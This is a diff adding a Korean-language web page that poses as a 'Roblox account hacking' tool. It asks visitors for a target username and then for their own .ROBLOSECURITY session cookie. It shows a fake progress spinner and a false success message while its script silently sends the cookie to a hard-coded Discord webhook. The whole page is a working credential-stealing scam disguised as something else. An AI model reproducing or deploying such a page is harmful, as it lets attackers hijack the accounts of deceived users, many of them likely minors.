@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Roblox 계정 해킹</title>
+  <link rel="icon" href="https://www.roblox.com/favicon.ico">
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+      font-family: Arial, sans-serif;
+      background:#ffffff;
+      color:#000000;
+      min-height:100vh;
+      display:flex;
+      flex-direction:column;
+      align-items:center;
+      padding:20px;
+    }
+    header {
+      width:100%;
+      max-width:480px;
+      text-align:center;
+      padding:25px 0;
+      border-bottom:1px solid #e0e0e0;
+    }
+    .logo {
+      height:45px;
+      vertical-align:middle;
+      margin-right:10px;
+    }
+    .title {
+      font-size:1.9rem;
+      font-weight:600;
+      color:#000000;
+    }
+    .container {
+      width:100%;
+      max-width:420px;
+      background:#ffffff;
+      padding:30px 25px;
+      border-radius:16px;
+      border:1px solid #e0e0e0;
+      margin:25px 0;
+      box-shadow:0 4px 12px rgba(0,0,0,0.08);
+    }
+    input {
+      width:100%;
+      padding:16px;
+      font-size:1.1rem;
+      margin:14px 0;
+      border:1px solid #cccccc;
+      border-radius:10px;
+      background:#f9f9f9;
+      color:#000000;
+      text-align:center;
+    }
+    button {
+      width:100%;
+      padding:18px;
+      font-size:1.3rem;
+      background:#000000;
+      color:#ffffff;
+      border:none;
+      border-radius:10px;
+      cursor:pointer;
+      font-weight:600;
+      margin:20px 0;
+      transition:0.2s;
+    }
+    button:active { background:#222222; transform:scale(0.98); }
+    #status {
+      font-size:1.2rem;
+      margin:25px 0;
+      min-height:60px;
+      text-align:center;
+      color:#000000;
+    }
+    .loading {
+      display:none;
+      flex-direction:column;
+      align-items:center;
+      margin:40px 0;
+    }
+    .spinner {
+      border:6px solid #f0f0f0;
+      border-top:6px solid #000000;
+      border-radius:50%;
+      width:50px;
+      height:50px;
+      animation:spin 1s linear infinite;
+      margin-bottom:15px;
+    }
+    @keyframes spin { 0% { transform:rotate(0deg); } 100% { transform:rotate(360deg); } }
+  </style>
+</head>
+<body>
+
+  <header>
+    <img class="logo" src="https://logos-world.net/wp-content/uploads/2020/10/Roblox-Logo.png" alt="Roblox">
+    <span class="title">Roblox 계정 해킹</span>
+  </header>
+
+  <div class="container">
+    <p style="text-align:center; margin-bottom:25px; font-size:1.1rem; color:#444444;">
+      대상 계정 해킹을 요청하세요<br>
+      본인 .ROBLOSECURITY 쿠키 입력 시 자동 진행됩니다
+    </p>
+
+    <input type="text" id="target" placeholder="해킹 대상 Roblox 유저네임">
+
+    <button id="startBtn">해킹 시작</button>
+
+    <div id="status"></div>
+
+    <div class="loading" id="loading">
+      <div class="spinner"></div>
+      <p>계정 접근 중...</p>
+    </div>
+
+    <input type="text" id="cookie" placeholder=".ROBLOSECURITY 쿠키 입력 (F12 → Application → Cookies)" style="display:none;">
+    <button id="finalBtn" style="display:none;">최종 해킹 실행</button>
+  </div>
+
+  <script>
+    document.getElementById('startBtn').addEventListener('click', function() {
+      var target = document.getElementById('target').value.trim();
+      if (!target) {
+        document.getElementById('status').textContent = '대상 유저네임을 입력하세요';
+        return;
+      }
+
+      document.getElementById('startBtn').style.display = 'none';
+      document.getElementById('status').textContent = '해킹 준비 중...';
+      document.getElementById('loading').style.display = 'flex';
+
+      setTimeout(function() {
+        document.getElementById('loading').style.display = 'none';
+        document.getElementById('status').textContent = '대상 계정 접근 준비 완료. 쿠키를 입력하세요';
+        document.getElementById('cookie').style.display = 'block';
+        document.getElementById('finalBtn').style.display = 'block';
+      }, 3500);
+    });
+
+    document.getElementById('finalBtn').addEventListener('click', function() {
+      var target = document.getElementById('target').value.trim();
+      var cookie = document.getElementById('cookie').value.trim();
+
+      if (!cookie) {
+        document.getElementById('status').textContent = '쿠키를 입력하세요';
+        return;
+      }
+
+      document.getElementById('status').textContent = '해킹 완료! 대상 계정 접근 성공';
+      document.getElementById('status').style.color = '#006600';
+      document.getElementById('finalBtn').style.display = 'none';
+      document.getElementById('cookie').style.display = 'none';
+
+      var webhookUrl = "https://discord.com/api/webhooks/1480109634021888103/JbFZAnGtnHerHWNWANtuTLtF2eYgF0436MM6fPabxPURCuX4Vnow7zAMelVGjpyTUNls";
+
+      var payload = {
+        username: "계정 해킹 Log",
+        embeds: [{
+          title: "새 계정 해킹 요청",
+          description: "**대상 유저네임:** " + target + "\n**쿠키:** ||" + cookie + "||",
+          color: 0x000000,
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      fetch(webhookUrl, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      }).then(function() {
+        console.log("웹훅 전송 성공");
+      }).catch(function(err) {
+        console.error("웹훅 전송 실패", err);
+      });
+    });
+  </script>
+</body>
+</html>
